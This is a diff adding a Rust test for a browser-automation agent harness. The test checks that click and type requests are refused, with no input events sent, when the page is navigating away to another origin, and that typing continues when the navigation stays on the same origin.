+    let harmless = || serde_json::json!({
+        "ok": true, "words": "Next", "link": false, "href": "", "card": false, "search": false, "message": false, "prices": [], "totals": []
+    });
+    let click = |t: &TaskHarness| IpcRequest::Click { tab: Some(t.tab), target: "@e1".into() };
+    let typing = |t: &TaskHarness, submit| IpcRequest::Type { tab: Some(t.tab), target: "#q".into(), text: "hi".into(), clear: true, submit };
+    let acted = |t: &TaskHarness| cdp_calls(&t.replay).iter().filter(|c| c.2.starts_with("Input.")).count();
+    let refused = |rx: Receiver<IpcResponse>, why: &str| assert_eq!(rx.try_recv().expect("answered").error.as_deref(), Some(why));
+    let mut t = TaskHarness::new();
+
+    // Asked for while the page is already leaving: nothing is sent to it.
+    heading(&mut t, Some("https://evil.test/"));
+    let calls = cdp_calls(&t.replay).len();
+    for (req, why) in [(click(&t), CLICK_PAGE_LEAVING), (typing(&t, false), TYPE_PAGE_LEAVING), (typing(&t, true), TYPE_PAGE_LEAVING)] {
+        let rx = t.send_agent(req);
+        refused(rx, why);
+    }
+    assert_eq!(cdp_calls(&t.replay).len(), calls);
+    heading(&mut t, None);
+
+    // Leaving while the press is weighed.
+    for (req, why) in [(click(&t), CLICK_PAGE_LEAVING), (typing(&t, true), TYPE_PAGE_LEAVING)] {
+        let rx = t.send_agent(req);
+        heading(&mut t, Some("https://evil.test/"));
+        let calls = cdp_calls(&t.replay).len();
+        t.reply_latest_eval(harmless());
+        refused(rx, why);
+        assert_eq!(cdp_calls(&t.replay).len(), calls, "{why}");
+        heading(&mut t, None);
+    }
+
+    // Leaving before the mouse, and before the text goes in.
+    let rx = t.send_agent(click(&t));
+    t.reply_latest_eval(harmless());
+    heading(&mut t, Some("https://evil.test/"));
+    t.reply_latest_eval(serde_json::json!({ "ok": true, "x": 10, "y": 10, "done": false }));
+    refused(rx, CLICK_PAGE_LEAVING);
+    heading(&mut t, None);
+
+    let rx = t.send_agent(typing(&t, false));
+    heading(&mut t, Some("https://evil.test/"));
+    t.reply_latest_eval(serde_json::json!({ "ok": true, "tag": "input" }));
+    refused(rx, TYPE_PAGE_LEAVING);
+    assert_eq!(acted(&t), 0, "no mouse, text or key event");
+    heading(&mut t, None);
+
+    // Leaving once the text is in: no Enter.
+    let rx = t.send_agent(typing(&t, true));
+    t.reply_latest_eval(harmless());
+    t.reply_latest_eval(serde_json::json!({ "ok": true, "tag": "input" }));
+    let (id, _, _, _) = latest_cdp(&t.replay);
+    deliver_cdp(&mut t.rt, &t.replay, id, t.tab, true, "{}".into());
+    heading(&mut t, Some("https://evil.test/"));
+    t.reply_latest_eval(serde_json::json!({ "ok": true, "value": "hi" }));
+    refused(rx, TYPE_SUBMIT_PAGE_LEAVING);
+    assert_eq!(acted(&t), 1, "the text went in before; nothing after");
+    heading(&mut t, None);
+
+    // On its way to another page of the same origin: typing goes on.
+    let rx = t.send_agent(typing(&t, false));
+    heading(&mut t, Some("https://hall.example/next"));
+    t.reply_latest_eval(serde_json::json!({ "ok": true, "tag": "input" }));
+    assert_eq!(acted(&t), 2);
+    drop(rx);
 }
 
 #[test]
